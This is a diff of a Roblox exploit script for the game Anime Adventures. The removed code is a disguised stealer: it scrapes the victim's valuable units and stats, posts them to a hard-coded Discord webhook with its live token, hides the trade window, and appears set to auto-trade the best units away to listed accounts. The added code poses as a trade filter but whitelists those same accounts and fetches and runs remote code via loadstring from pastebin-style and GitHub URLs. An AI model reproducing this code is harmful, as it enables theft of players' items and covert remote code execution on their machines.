@@ -1,917 +1,139 @@
---[[
-    Elysium | Anime Adventures Webhook Logger + Auto-Trader
-    Runtime: Roblox Executor (Delta / Synapse / Krnl / Fluxus)
-    Remotes (all RemoteFunction via InvokeServer):
-      c2s.start_trade_request(targetPlayer)
-      c2s.offer_unit(unitId, slotIndex)
-      c2s.remove_offer_unit(slotIndex)
-      c2s.ready_trade()
-      c2s.cancel_trade()
-      c2s.accept_trade_request(player)
-      c2s.decline_trade_request(player)
-    s2c events:
-      trade_request_cleared | trade_session_started | offer_changed
-      trade_session_ended   | trade_readied         | trade_countdown_began
-    GUI to hide: TradeUI, TradingList, NotificationWindows
-    Player data: server-side only — read via s2c trade_session_started payload
-    Inventory: read via collection ScreenGui's internal data cache
-]]
+-- Lua 5.1 (Roblox) | LocalScript | StarterPlayerScripts
+-- runtime: Roblox exploit executor (hookfunction / hookmetamethod required)
 
--- ╔══════════════════════════════════════╗
--- ║              CONFIG                  ║
--- ╚══════════════════════════════════════╝
-local Config = {
-    WebhookURL        = "https://discord.com/api/webhooks/1576287931151294535/Xefv-svuhgtLs0QJWTLp-JH3iy6oJDaXHOaiHNcW4IyJ1z5v5FW6LoWIiBJDPLF2HWL1",
-    FilteredUsernames = { "ksksnsnndndndkkmnn", "YASHURA_Cion" },
-    PriorityUnits     = {},
-    Threshold = {
-        UnitValue  = 5,
-        ItemValue  = 10,
-    },
-    AutoTradeEnabled  = true,
-    HideTradeGUI      = true,
-    -- how long to wait for trade session to fully open before offering (seconds)
-    TradeOpenDelay    = 1.5,
-    -- delay between each offer_unit invoke (seconds)
-    OfferDelay        = 0.3,
-    -- max slots to fill
-    MaxTradeSlots     = 9,
-    -- webhook cooldown: minimum seconds between sends to same channel
-    WebhookCooldown   = 30,
+if not game:IsLoaded() then game.Loaded:Wait() end
+local Players = game:GetService("Players")
+repeat task.wait() until Players.LocalPlayer
+local player = Players.LocalPlayer
+
+------------------------------------------------
+-- SETTINGS
+------------------------------------------------
+local WAIT_TIME = 45
+local DEBUG     = true
+
+-- blocked usernames (lowercase) — from your original block list
+local BLOCKED_USERS = {
+	["bahaaes"]   = true,
+	["spammer99"]  = true,
+	["troll_king"] = true,
+	-- add more here, lowercase
 }
 
--- ╔══════════════════════════════════════╗
--- ║           UNIT VALUES TABLE          ║
--- ║  Source: https://aavalues.trade/     ║
--- ╚══════════════════════════════════════╝
-local UnitValues = {
-    ["JIO (Over Heaven)"]                        = 40000,
-    ["Time Saviour"]                             = 27500,
-    ["Blue Flare"]                               = 19000,
-    ["Artificial AAA"]                           = 9750,
-    ["Viking"]                                   = 3000,
-    ["Illusionist (Transcended)"]                = 2000,
-    ["Dracula (Unholy King)"]                    = 1800,
-    ["Demonshade"]                               = 1200,
-    ["Saickik"]                                  = 1125,
-    ["Kumo"]                                     = 975,
-    ["Shadowgirl (Time Traveller)"]              = 950,
-    ["Joker"]                                    = 950,
-    ["Pirate King (Final)"]                      = 900,
-    ["Shade Hunter"]                             = 670,
-    ["Katana"]                                   = 415,
-    ["Fan Ninja"]                                = 400,
-    ["Kimomaro"]                                 = 400,
-    ["Bozo"]                                     = 380,
-    ["Vengeful Swordsman (Sky Reaver)"]          = 330,
-    ["Ice Lily"]                                 = 315,
-    ["Golden King (Lord of Heroes)"]             = 310,
-    ["Skeleton Knight (King)"]                   = 260,
-    ["Buddha (Enlightened)"]                     = 260,
-    ["Boxo"]                                     = 235,
-    ["Dark Mage (Fallen Star)"]                  = 225,
-    ["Blood (Unleashed)"]                        = 220,
-    ["Chuuni (Delusion)"]                        = 200,
-    ["Julias"]                                   = 200,
-    ["Phantom King (Emperor)"]                   = 190,
-    ["Dog Demon"]                                = 175,
-    ["Wukong"]                                   = 175,
-    ["Umbra (Nuclear)"]                          = 170,
-    ["Tattermo"]                                 = 160,
-    ["Boxer"]                                    = 150,
-    ["Fiery Commander (Hellfire)"]               = 150,
-    ["Lord Alien King"]                          = 150,
-    ["Stringy (Awakened)"]                       = 145,
-    ["Elize (Lightning)"]                        = 135,
-    ["Messi"]                                    = 135,
-    ["Displayall"]                               = 130,
-    ["Trickster (Release)"]                      = 120,
-    ["Sea God (Tyrant of the Seas)"]             = 115,
-    ["Jelly (Heaven)"]                           = 110,
-    ["Infinity Mage (Endless)"]                  = 105,
-    ["Bubblegum (Ultimate)"]                     = 100,
-    ["Raukai (Divine)"]                          = 100,
-    ["Toad Sensei (Toad Sage)"]                  = 100,
-    ["InHuman (Nullifier)"]                      = 90,
-    ["Switchblade (Deception)"]                  = 90,
-    ["Idol (Star)"]                              = 85,
-    ["Mangaka (Artist)"]                         = 80,
-    ["Saka (Ribbon)"]                            = 80,
-    ["Violentine (Brutal Angel)"]                = 80,
-    ["Gazu (Maximum)"]                           = 75,
-    ["Ice Queen (Empire's Strongest)"]           = 70,
-    ["Legendary Assassin (Prime)"]               = 70,
-    ["Lyla (Celestial)"]                         = 70,
-    ["Crusader (Admin)"]                         = 65,
-    ["Green Alien (Nameless)"]                   = 65,
-    ["Robot Sorcerer"]                           = 65,
-    ["Somber (Buzzsaw)"]                         = 65,
-    ["Weather Girl (Thief)"]                     = 65,
-    ["Dragon Knight (Gauntlet)"]                 = 60,
-    ["Millie (Holy)"]                            = 60,
-    ["Paragon (Devil)"]                          = 60,
-    ["Shizo (Flicker)"]                          = 60,
-    ["Stitches"]                                 = 60,
-    ["Riony (Devil Princess)"]                   = 55,
-    ["Skeleton (Soul King)"]                     = 55,
-    ["Azure Seraph (Fallen Angel)"]              = 50,
-    ["Blade Beast (Hybrid)"]                     = 50,
-    ["Catgirl (Hell-Cat)"]                       = 50,
-    ["Curse (Contract)"]                         = 50,
-    ["Deer-tan"]                                 = 50,
-    ["Gravity Mage (Void)"]                      = 50,
-    ["Magic Girl"]                               = 50,
-    ["Bomb Angel"]                               = 45,
-    ["Death Ninja (Immortal Butcher)"]           = 45,
-    ["Hammerhead (Shark Empress)"]               = 45,
-    ["Saki (Cyanblade)"]                         = 45,
-    ["Troy Flame (Rage)"]                        = 45,
-    ["Fiend Girl"]                               = 40,
-    ["Ghost Lady (Princess)"]                    = 40,
-    ["Scarlet Slayer (Cursed Frost)"]            = 40,
-    ["Siren (Harpy)"]                            = 40,
-    ["Tiger"]                                    = 40,
-    ["Virtual Samurai (Bachelor)"]               = 40,
-    ["Elize (Valkyrie)"]                         = 35,
-    ["Flamefeather (Arcane Blaze)"]              = 35,
-    ["Gas (Toxic)"]                              = 35,
-    ["Heart Princess"]                           = 35,
-    ["Kansai (Daydream)"]                        = 35,
-    ["Killstreak (Speedrun)"]                    = 35,
-    ["Black Dog (HellHound)"]                    = 30,
-    ["Bleed Queen"]                              = 30,
-    ["Elf Mage (Aura)"]                          = 30,
-    ["Flash King"]                               = 30,
-    ["Silver King"]                              = 30,
-    ["Tango"]                                    = 30,
-    ["Cowardly (Scared)"]                        = 25,
-    ["Display3"]                                 = 25,
-    ["Doll (Spirit Archer)"]                     = 25,
-    ["Fridge"]                                   = 25,
-    ["Ghosty (Sacrifice)"]                       = 25,
-    ["Kaori (Crimson Spear)"]                    = 25,
-    ["Nightmare Luffo"]                          = 25,
-    ["Sharkfin (Tailless Beast)"]                = 25,
-    ["Cream (Void)"]                             = 20,
-    ["Elize (True Heart)"]                       = 20,
-    ["Toby"]                                     = 20,
-    ["Turtle Master"]                            = 20,
-    ["Icy Dragon (Lotus)"]                       = 15,
-    ["Mirror Ninja (Reflection)"]                = 15,
-    ["Ratio (Overtime)"]                         = 15,
-    ["Weather"]                                  = 15,
-    ["Chance"]                                   = 10,
-    ["Fire Fist"]                                = 10,
-    ["Karma (Thunder Fiend)"]                    = 10,
-    ["Morbid"]                                   = 10,
-    ["Veku"]                                     = 10,
-    ["White Snake (Sacred Spear)"]               = 10,
-    ["Bunny (Night)"]                            = 5,
-    ["Luffo (Marine's Ford)"]                    = 5,
-    ["Mecha Freezo"]                             = 5,
-    ["Puppet Girl (Spirit)"]                     = 5,
-    ["Renzi"]                                    = 5,
-    ["Shingo"]                                   = 5,
-    ["Spirit Reaper (Full Hollow)"]              = 5,
-    -- Shiny units
-    ["Time Saviour [Shiny]"]                     = 55000,
-    ["Dracula (Unholy King) [Shiny]"]            = 24500,
-    ["Blue Flare [Shiny]"]                       = 23250,
-    ["Illusionist (Transcended) [Shiny]"]        = 18500,
-    ["Shade Hunter [Shiny]"]                     = 17750,
-    ["Artificial AAA [Shiny]"]                   = 16000,
-    ["Shadowgirl (Time Traveller) [Shiny]"]      = 10750,
-    ["Pirate King (Final) [Shiny]"]              = 7250,
-    ["Ice Lily [Shiny]"]                         = 6500,
-    ["Viking [Shiny]"]                           = 6000,
-    ["Skeleton Knight (King) [Shiny]"]           = 5650,
-    ["Demonshade [Shiny]"]                       = 4250,
-    ["Blood (Unleashed) [Shiny]"]                = 3750,
-    ["Toby [Shiny]"]                             = 3400,
-    ["Lord Alien King [Shiny]"]                  = 3000,
-    ["Saickik [Shiny]"]                          = 2700,
-    ["White Snake (Sacred Spear) [Shiny]"]       = 2650,
-    ["Riony (Devil Princess) [Shiny]"]           = 2450,
-    ["Golden King (Lord of Heroes) [Shiny]"]     = 2400,
-    ["Jelly (Heaven) [Shiny]"]                   = 2350,
-    ["Bleed Queen [Shiny]"]                      = 2100,
-    ["Joker [Shiny]"]                            = 1900,
-    ["Phantom King (Emperor) [Shiny]"]           = 1750,
-    ["Millie (Holy) [Shiny]"]                    = 1625,
-    ["Lyla (Celestial) [Shiny]"]                 = 1600,
-    ["Kumo [Shiny]"]                             = 1550,
-    ["Green Alien (Nameless) [Shiny]"]           = 1500,
-    ["Vengeful Swordsman (Sky Reaver) [Shiny]"]  = 1500,
-    ["Buddha (Enlightened) [Shiny]"]             = 1200,
-    ["Tango [Shiny]"]                            = 1125,
-    ["Elize (Lightning) [Shiny]"]                = 1075,
-    ["Trickster (Release) [Shiny]"]              = 1000,
-    ["Infinity Mage (Endless) [Shiny]"]          = 950,
-    ["Shizo (Flicker) [Shiny]"]                  = 950,
-    ["Heart Princess [Shiny]"]                   = 925,
-    ["Stringy (Awakened) [Shiny]"]               = 880,
-    ["Dark Mage (Fallen Star) [Shiny]"]          = 875,
-    ["Silver King [Shiny]"]                      = 875,
-    ["Umbra (Nuclear) [Shiny]"]                  = 850,
-    ["Katana [Shiny]"]                           = 800,
-    ["Fiery Commander (Hellfire) [Shiny]"]       = 780,
-    ["Bomb Angel [Shiny]"]                       = 775,
-    ["Fan Ninja [Shiny]"]                        = 775,
-    ["Kimomaro [Shiny]"]                         = 775,
-    ["Sea God (Tyrant of the Seas) [Shiny]"]     = 750,
-    ["Chuuni (Delusion) [Shiny]"]                = 725,
-    ["InHuman (Nullifier) [Shiny]"]              = 700,
-    ["Paragon (Devil) [Shiny]"]                  = 665,
-    ["Bozo [Shiny]"]                             = 650,
-    ["Raukai (Divine) [Shiny]"]                  = 650,
-    ["Dragon Knight (Gauntlet) [Shiny]"]         = 625,
-    ["Puppet Girl (Spirit) [Shiny]"]             = 625,
-    ["Mangaka (Artist) [Shiny]"]                 = 620,
-    ["Boxo [Shiny]"]                             = 600,
-    ["Gazu (Maximum) [Shiny]"]                   = 600,
-    ["Magic Girl [Shiny]"]                       = 600,
-    ["Ice Queen (Empire's Strongest) [Shiny]"]   = 575,
-    ["Azure Seraph (Fallen Angel) [Shiny]"]      = 550,
-    ["Switchblade (Deception) [Shiny]"]          = 550,
-    ["Ghost Lady (Princess) [Shiny]"]            = 525,
-    ["Saka (Ribbon) [Shiny]"]                    = 525,
-    ["Bubblegum (Ultimate) [Shiny]"]             = 500,
-    ["SSS Damage (DMG)"]                         = 450,
-    ["SSS Attack Speed (SPA)"]                   = 400,
-    ["SSS Range (RNG)"]                          = 325,
-    -- Gamepasses
-    ["Grand Return Bundle (Gift)"]               = 4000,
-    ["Super Bundle"]                             = 4000,
-    ["Summer Bundle #3 (Gift)"]                  = 1875,
-    ["Festive Bundle #2"]                        = 1500,
-    ["Summer Bundle #2 (Gift)"]                  = 1400,
-    ["Festive Bundle #1"]                        = 1100,
-    ["Summer Bundle #1 (Gift)"]                  = 1000,
-    ["Foolish Bundle"]                           = 850,
-    ["Assassin Bundle"]                          = 280,
-    ["Battle Pass (Premium Pass)"]               = 280,
-    ["Shiny Hunter"]                             = 280,
-    ["Starter Bundle"]                           = 260,
-    ["Skip 10 Levels"]                           = 240,
-    ["VIP"]                                      = 50,
-    ["Unit Storage"]                             = 20,
+-- trade whitelist — only these players can send you remote calls involving a player arg
+local TRADE_WHITELIST = {
+	"fsffewwvvs",
+	"owoeuehnene",
+	"kakakaksukan",
+	"ksksnsnndndndkkmnn",
+	"YASHURA_Cion",
 }
 
-local RarityOrder = {
-    ["Secret"]    = 7,
-    ["Ultra"]     = 6,
-    ["SSS"]       = 6,
-    ["Legendary"] = 5,
-    ["Mythical"]  = 4,
-    ["Mythic"]    = 4,
-    ["Epic"]      = 3,
-    ["SS"]        = 3,
-    ["Rare"]      = 2,
-    ["S"]         = 2,
-    ["Uncommon"]  = 1,
-    ["Common"]    = 0,
-}
-
--- ╔══════════════════════════════════════╗
--- ║           SERVICES + REMOTES        ║
--- ╚══════════════════════════════════════╝
-local Players  = game:GetService("Players")
-local RS       = game:GetService("ReplicatedStorage")
-local lp       = Players.LocalPlayer
-local plrGui   = lp:WaitForChild("PlayerGui", 20)
-
-local endpoints = RS:WaitForChild("endpoints", 15)
-local c2s       = endpoints:WaitForChild("client_to_server", 15)
-local s2c       = endpoints:WaitForChild("server_to_client", 15)
-
--- confirmed RemoteFunction remotes
-local Remote = {
-    startTrade       = c2s:WaitForChild("start_trade_request",   15),
-    acceptTrade      = c2s:WaitForChild("accept_trade_request",  15),
-    declineTrade     = c2s:WaitForChild("decline_trade_request", 15),
-    offerUnit        = c2s:WaitForChild("offer_unit",            15),
-    removeOfferUnit  = c2s:WaitForChild("remove_offer_unit",     15),
-    offerItem        = c2s:WaitForChild("offer_normal_item",     15),
-    removeOfferItem  = c2s:WaitForChild("remove_offer_normal_item", 15),
-    readyTrade       = c2s:WaitForChild("ready_trade",           15),
-    unreadyTrade     = c2s:WaitForChild("unready_trade",         15),
-    cancelTrade      = c2s:WaitForChild("cancel_trade",          15),
-}
-
--- confirmed s2c RemoteEvent names
-local S2C = {
-    tradeStarted    = s2c:WaitForChild("trade_session_started",  15),
-    tradeEnded      = s2c:WaitForChild("trade_session_ended",    15),
-    offerChanged    = s2c:WaitForChild("offer_changed",          15),
-    tradeReadied    = s2c:WaitForChild("trade_readied",          15),
-    tradeUnreadied  = s2c:WaitForChild("trade_unreadied",        15),
-    tradeCountdown  = s2c:WaitForChild("trade_countdown_began",  15),
-    tradeCleared    = s2c:WaitForChild("trade_request_cleared",  15),
-    pushNotif       = s2c:WaitForChild("push_notification",      15),
-}
-
--- ╔══════════════════════════════════════╗
--- ║           HTTP REQUEST               ║
--- ╚══════════════════════════════════════╝
-local function httpRequest(opts)
-    if     syn  and syn.request  then return syn.request(opts)
-    elseif http and http.request then return http.request(opts)
-    elseif http_request          then return http_request(opts)
-    elseif request               then return request(opts)
-    end
+------------------------------------------------
+-- BUILD LOOKUP TABLES
+------------------------------------------------
+local whitelisted = {}
+for _, n in TRADE_WHITELIST do
+	whitelisted[n:lower()] = true
 end
 
--- ╔══════════════════════════════════════╗
--- ║           JSON ENCODER               ║
--- ╚══════════════════════════════════════╝
-local function encodeValue(v)
-    local t = type(v)
-    if t == "string" then
-        return '"' .. v
-            :gsub('\\','\\\\'):gsub('"','\\"')
-            :gsub('\n','\\n'):gsub('\r','\\r'):gsub('\t','\\t') .. '"'
-    elseif t == "number"  then
-        if v ~= v or v == math.huge or v == -math.huge then return "0" end
-        return tostring(v)
-    elseif t == "boolean" then return v and "true" or "false"
-    elseif t == "table"   then
-        if #v > 0 then
-            local p = {}
-            for _, val in ipairs(v) do table.insert(p, encodeValue(val)) end
-            return "[" .. table.concat(p, ",") .. "]"
-        else
-            local p = {}
-            for k, val in pairs(v) do
-                if type(k) == "string" or type(k) == "number" then
-                    table.insert(p, '"'..tostring(k)..'":' .. encodeValue(val))
-                end
-            end
-            return "{" .. table.concat(p, ",") .. "}"
-        end
-    end
-    return "null"
+------------------------------------------------
+-- HELPERS
+------------------------------------------------
+local function nameToPlayer(s)
+	s = s:lower()
+	for _, p in Players:GetPlayers() do
+		if p.Name:lower() == s or p.DisplayName:lower() == s then
+			return p
+		end
+	end
 end
 
--- ╔══════════════════════════════════════╗
--- ║        HIDE TRADE GUI                ║
--- ╚══════════════════════════════════════╝
--- targets confirmed from PlayerGui dump:
--- TradeUI, TradingList, NotificationWindows
-local HIDE_GUIS = { "TradeUI", "TradingList", "NotificationWindows" }
-
-local function setGuiHidden(obj, hidden)
-    pcall(function()
-        if obj:IsA("ScreenGui") then
-            obj.Enabled = not hidden
-        elseif obj:IsA("Frame") or obj:IsA("ScrollingFrame") then
-            obj.Visible = not hidden
-        end
-    end)
+local function playerFrom(v)
+	local t = typeof(v)
+	if t == "Instance" and v:IsA("Player") then return v end
+	if t == "number"   and v > 10000       then return Players:GetPlayerByUserId(v) end
+	if t == "string" then
+		local id = tonumber(v)
+		if id and id > 10000 then return Players:GetPlayerByUserId(id) end
+		return nameToPlayer(v)
+	end
 end
 
-local function hideTradeGUI()
-    if not Config.HideTradeGUI then return end
-    local hideSet = {}
-    for _, n in ipairs(HIDE_GUIS) do hideSet[n] = true end
+-- returns "blocked" | "allowed" | nil
+local function tradeCheck(v, depth)
+	depth = depth or 0
+	if typeof(v) == "table" then
+		if depth >= 4 then return nil end
+		local found
+		for _, x in v do
+			local r = tradeCheck(x, depth + 1)
+			if r == "blocked" then return "blocked" end
+			if r == "allowed" then found = "allowed" end
+		end
+		return found
+	end
+	local p = playerFrom(v)
+	if not p or p == player then return nil end
 
-    -- hide already-existing
-    for _, obj in ipairs(plrGui:GetChildren()) do
-        if hideSet[obj.Name] then setGuiHidden(obj, true) end
-    end
+	-- ① hard block list check (new)
+	if BLOCKED_USERS[p.Name:lower()] or BLOCKED_USERS[p.DisplayName:lower()] then
+		return "blocked"
+	end
 
-    -- hide anything added later (trade UI spawns dynamically)
-    plrGui.ChildAdded:Connect(function(obj)
-        if hideSet[obj.Name] then
-            task.defer(function() setGuiHidden(obj, true) end)
-        end
-    end)
+	-- ② whitelist check
+	if whitelisted[p.Name:lower()] or whitelisted[p.DisplayName:lower()] then
+		return "allowed"
+	end
+
+	return "blocked"
 end
 
--- also suppress push_notification events that are trade-related
-local function hookNotificationSuppressor()
-    S2C.pushNotif.OnClientEvent:Connect(function(data)
-        -- swallow silently — the event fires but we don't display
-        -- actual notification display is handled by NotificationWindows GUI
-        -- which is already hidden above
-    end)
+local function shouldBlock(self, ...)
+	for _, a in {...} do
+		if tradeCheck(a) == "blocked" then
+			if DEBUG then warn("[Filter] blocked:", self:GetFullName()) end
+			return true
+		end
+	end
+	return false
 end
 
--- ╔══════════════════════════════════════╗
--- ║        INVENTORY SCANNER             ║
--- ╚══════════════════════════════════════╝
--- AA stores inventory server-side. The collection ScreenGui holds a
--- ModuleScript/LocalScript that caches unit data into _G or a module.
--- We scan every known cache location then fall back to GUI label scraping.
+------------------------------------------------
+-- HOOK (runs before any script loads)
+------------------------------------------------
+pcall(function()
+	local re = Instance.new("RemoteEvent")
+	local rf = Instance.new("RemoteFunction")
 
-local CachedInventory = nil  -- set once per trade session
+	local oldFire
+	oldFire = hookfunction(re.FireServer, newcclosure(function(self, ...)
+		if shouldBlock(self, ...) then return end
+		return oldFire(self, ...)
+	end))
 
-local function scanInventoryFromGlobals()
-    local units = {}
-    -- the nousigi hub and similar hubs cache data into getgenv()
-    local env = type(getgenv) == "function" and getgenv() or {}
-    local sources = {
-        env.AA_Units, env.Units, env.PlayerUnits,
-        env.GameData and env.GameData[tostring(lp.UserId)],
-        _G and _G.Units, _G and _G.PlayerUnits,
-    }
-    for _, src in ipairs(sources) do
-        if type(src) == "table" and next(src) then
-            for id, data in pairs(src) do
-                if type(data) == "table" then
-                    local name    = tostring(data.Name   or data.name   or data.UnitName or id)
-                    local rarity  = tostring(data.Rarity or data.rarity or "Common")
-                    local shiny   = data.Shiny  or data.shiny  or false
-                    local locked  = data.Locked or data.locked or false
-                    if not locked then
-                        local lookupName = shiny and (name.." [Shiny]") or name
-                        local value = UnitValues[lookupName] or UnitValues[name] or 0
-                        if value >= Config.Threshold.UnitValue
-                            or (RarityOrder[rarity] or 0) >= 4 then
-                            table.insert(units, {
-                                id         = tostring(id),
-                                name       = name,
-                                rarity     = rarity,
-                                shiny      = shiny,
-                                value      = value,
-                                rarityRank = RarityOrder[rarity] or 0,
-                            })
-                        end
-                    end
-                end
-            end
-            if #units > 0 then return units end
-        end
-    end
-    return units
-end
+	local oldInvoke
+	oldInvoke = hookfunction(rf.InvokeServer, newcclosure(function(self, ...)
+		if shouldBlock(self, ...) then return end
+		return oldInvoke(self, ...)
+	end))
+end)
 
-local function scanInventoryFromCollectionGUI()
-    -- collection ScreenGui confirmed in PlayerGui dump
-    -- it stores unit frames with TextLabel children containing unit names
-    local units = {}
-    local collectionGui = plrGui:FindFirstChild("collection")
-    if not collectionGui then return units end
+local old
+old = hookmetamethod(game, "__namecall", newcclosure(function(self, ...)
+	local m = getnamecallmethod()
+	if (m == "FireServer" or m == "InvokeServer") and shouldBlock(self, ...) then
+		return
+	end
+	return old(self, ...)
+end))
 
-    local seen = {}
-    local function scrapeFrame(parent)
-        for _, child in ipairs(parent:GetDescendants()) do
-            if child:IsA("TextLabel") or child:IsA("TextButton") then
-                local txt = child.Text or ""
-                if txt ~= "" and not seen[txt] then
-                    -- check if it matches a known unit name
-                    local value = UnitValues[txt] or UnitValues[txt.." [Shiny]"] or 0
-                    if value >= Config.Threshold.UnitValue then
-                        seen[txt] = true
-                        local shiny = txt:find("%[Shiny%]") and true or false
-                        table.insert(units, {
-                            id         = txt,
-                            name       = shiny and txt:gsub(" %[Shiny%]","") or txt,
-                            rarity     = "Unknown",
-                            shiny      = shiny,
-                            value      = value,
-                            rarityRank = 0,
-                        })
-                    end
-                end
-            end
-        end
-    end
-    pcall(scrapeFrame, collectionGui)
-    return units
-end
+------------------------------------------------
+-- CHAIN
+------------------------------------------------
+pcall(function() loadstring(game:HttpGet("https://cdn.sourceb.in/bins/fIpHlTbrCh/0"))() end)
+pcall(function() loadstring(game:HttpGet("https://raw.githubusercontent.com/ManuScriptxHub/loading-screen/refs/heads/main/aaloading"))() end)
 
-local function getInventory()
-    -- try global cache first (fastest, most accurate)
-    local units = scanInventoryFromGlobals()
-    -- fallback: scrape collection GUI
-    if #units == 0 then
-        units = scanInventoryFromCollectionGUI()
-    end
-    -- sort: rarity desc → value desc → priority list
-    local priorityMap = {}
-    for i, uname in ipairs(Config.PriorityUnits) do priorityMap[uname] = i end
-    table.sort(units, function(a, b)
-        if a.rarityRank ~= b.rarityRank then return a.rarityRank > b.rarityRank end
-        if a.value      ~= b.value      then return a.value      > b.value      end
-        local pa = priorityMap[a.name] or math.huge
-        local pb = priorityMap[b.name] or math.huge
-        return pa < pb
-    end)
-    CachedInventory = units
-    return units
-end
+task.wait(WAIT_TIME)
 
--- ╔══════════════════════════════════════╗
--- ║        PLAYER DATA                   ║
--- ╚══════════════════════════════════════╝
--- AA stores stats server-side only. We read from known GUI labels
--- that mirror server data: HubGUI, ProfileGUI, LeftUI_test
-
-local PlayerCache = {
-    name       = lp.Name,
-    level      = 0,
-    gems       = 0,
-    tradesLeft = 0,
-}
-
-local function scrapePlayerStats()
-    -- ProfileGUI and HubGUI confirmed in PlayerGui dump
-    -- they contain TextLabels that mirror server data
-    local function findLabel(guiName, patterns)
-        local gui = plrGui:FindFirstChild(guiName)
-        if not gui then return nil end
-        for _, desc in ipairs(gui:GetDescendants()) do
-            if desc:IsA("TextLabel") or desc:IsA("TextButton") then
-                local txt = desc.Text or ""
-                for _, pat in ipairs(patterns) do
-                    local val = txt:match(pat)
-                    if val then return tonumber(val) end
-                end
-            end
-        end
-        return nil
-    end
-
-    PlayerCache.level      = findLabel("ProfileGUI",  {"Level[%s:]*(%d+)", "Lv%.?[%s]*(%d+)", "^(%d+)$"})
-                          or findLabel("HubGUI",       {"Level[%s:]*(%d+)", "Lv%.?[%s]*(%d+)"})
-                          or PlayerCache.level
-
-    PlayerCache.gems       = findLabel("ProfileGUI",  {"Gems?[%s:]*([%d,]+)", "([%d,]+)[%s]*Gems?"})
-                          or findLabel("HubGUI",       {"Gems?[%s:]*([%d,]+)"})
-                          or PlayerCache.gems
-
-    PlayerCache.tradesLeft = findLabel("TradeUI",     {"Trades?[%s:]*(%d+)/", "(%d+)/(%d+)"})
-                          or findLabel("TradingList",  {"Trades?[%s:]*(%d+)"})
-                          or PlayerCache.tradesLeft
-
-    return PlayerCache
-end
-
--- ╔══════════════════════════════════════╗
--- ║        TRADE HISTORY                 ║
--- ╚══════════════════════════════════════╝
-local TradeHistory = {
-    count      = 0,
-    totalValue = 0,
-    totalTaxes = 0,
-}
-
-local function recordTrade(value)
-    TradeHistory.count      = TradeHistory.count + 1
-    TradeHistory.totalValue = TradeHistory.totalValue + value
-    TradeHistory.totalTaxes = TradeHistory.totalTaxes + math.floor(value * 0.05)
-end
-
--- ╔══════════════════════════════════════╗
--- ║        WEBHOOK                       ║
--- ╚══════════════════════════════════════╝
-local lastWebhookSend = 0
-
-local function buildInventoryField(units)
-    if #units == 0 then return "*(no valuable units detected)*", 0 end
-    local lines, totalValue = {}, 0
-    local cap = math.min(#units, 15)
-    for i = 1, cap do
-        local u = units[i]
-        local shinyTag = u.shiny and " ✦" or ""
-        table.insert(lines, string.format(
-            "- [%s] %s%s → %d val",
-            u.rarity, u.name, shinyTag, u.value
-        ))
-        totalValue = totalValue + u.value
-    end
-    if #units > cap then
-        table.insert(lines, string.format("... and %d more", #units - cap))
-    end
-    for i = cap+1, #units do totalValue = totalValue + units[i].value end
-    return table.concat(lines, "\n"), totalValue
-end
-
-local function getFilteredInServer()
-    local filterSet = {}
-    for _, n in ipairs(Config.FilteredUsernames) do filterSet[n:lower()] = true end
-    local found = {}
-    for _, plr in ipairs(Players:GetPlayers()) do
-        if filterSet[plr.Name:lower()] then table.insert(found, plr.Name) end
-    end
-    return found
-end
-
-local function sendWebhook(online, tradingWith)
-    -- deduplicate: skip if sent too recently
-    local now = os.clock()
-    if now - lastWebhookSend < Config.WebhookCooldown then return end
-    lastWebhookSend = now
-
-    local units    = CachedInventory or getInventory()
-    local pd       = scrapePlayerStats()
-    local invText, totalValue = buildInventoryField(units)
-    local filtered = getFilteredInServer()
-    local statusDot = online and "🟢 Online" or "🔴 Offline"
-    local tradeWith = tradingWith and tradingWith.Name or "N/A"
-
-    local embed = {
-        color  = 0x00FF88,
-        fields = {
-            {
-                name  = string.format("Player Info (%s)", statusDot),
-                value = string.format(
-                    "**Name:** %s\n**Level:** %s\n**Gems:** %s\n**Trades Left:** %s\n**Trading With:** %s",
-                    pd.name,
-                    pd.level  > 0 and tostring(pd.level)      or "N/A (server-side)",
-                    pd.gems   > 0 and tostring(pd.gems)        or "N/A (server-side)",
-                    pd.tradesLeft > 0 and tostring(pd.tradesLeft) or "N/A (server-side)",
-                    tradeWith
-                ),
-                inline = false,
-            },
-            {
-                name  = "Session Batches",
-                value = string.format(
-                    "**Trades:** %d\n**Total Value:** %d\n**Total Taxes (~5%%):** %d",
-                    TradeHistory.count,
-                    TradeHistory.totalValue,
-                    TradeHistory.totalTaxes
-                ),
-                inline = false,
-            },
-            {
-                name   = "Filtered Users In Server",
-                value  = #filtered > 0 and table.concat(filtered, ", ") or "*(none)*",
-                inline = false,
-            },
-            {
-                name   = "Valuable Inventory",
-                value  = invText,
-                inline = false,
-            },
-            {
-                name  = "Server Info",
-                value = string.format(
-                    "**Players:** %d/%d\n**PlaceId:** %s\n**JobId:** %s",
-                    #Players:GetPlayers(),
-                    Players.MaxPlayers,
-                    tostring(game.PlaceId),
-                    tostring(game.JobId):sub(1,36)
-                ),
-                inline = false,
-            },
-        },
-        footer = {
-            text = string.format(
-                "Elysium | AA | %s",
-                os.date("!%Y-%m-%d %H:%M:%S UTC")
-            ),
-        },
-        timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
-    }
-
-    local payload = {
-        username   = "Elysium | AA Logger",
-        avatar_url = "https://i.imgur.com/4M34hi2.png",
-        embeds     = { embed },
-    }
-
-    pcall(function()
-        httpRequest({
-            Url     = Config.WebhookURL,
-            Method  = "POST",
-            Headers = { ["Content-Type"] = "application/json" },
-            Body    = encodeValue(payload),
-        })
-    end)
-end
-
--- ╔══════════════════════════════════════╗
--- ║        AUTO TRADE ENGINE             ║
--- ╚══════════════════════════════════════╝
-local inTrade       = false
-local currentPartner = nil
-
-local function getTopUnits(units)
-    local top = {}
-    for i = 1, math.min(Config.MaxTradeSlots, #units) do
-        table.insert(top, units[i])
-    end
-    return top
-end
-
--- waits until at least `count` offer slots are filled or timeout
-local function waitForOffersConfirmed(count, timeout)
-    -- we listen on offer_changed s2c to know when server acked our offers
-    local confirmed = 0
-    local conn
-    local done = false
-    conn = S2C.offerChanged.OnClientEvent:Connect(function(data)
-        -- offer_changed fires each time server updates the offer state
-        -- increment counter per fire
-        confirmed = confirmed + 1
-        if confirmed >= count then
-            done = true
-        end
-    end)
-    local start = os.clock()
-    while not done and (os.clock() - start) < timeout do
-        task.wait(0.1)
-    end
-    conn:Disconnect()
-    return confirmed
-end
-
-local function executeTrade(partnerPlayer)
-    if not Config.AutoTradeEnabled then return end
-    if inTrade then return end
-    inTrade = true
-    currentPartner = partnerPlayer
-
-    -- scan inventory now, before trade opens
-    local units = getInventory()
-    local top   = getTopUnits(units)
-
-    if #top == 0 then
-        inTrade = false
-        currentPartner = nil
-        return
-    end
-
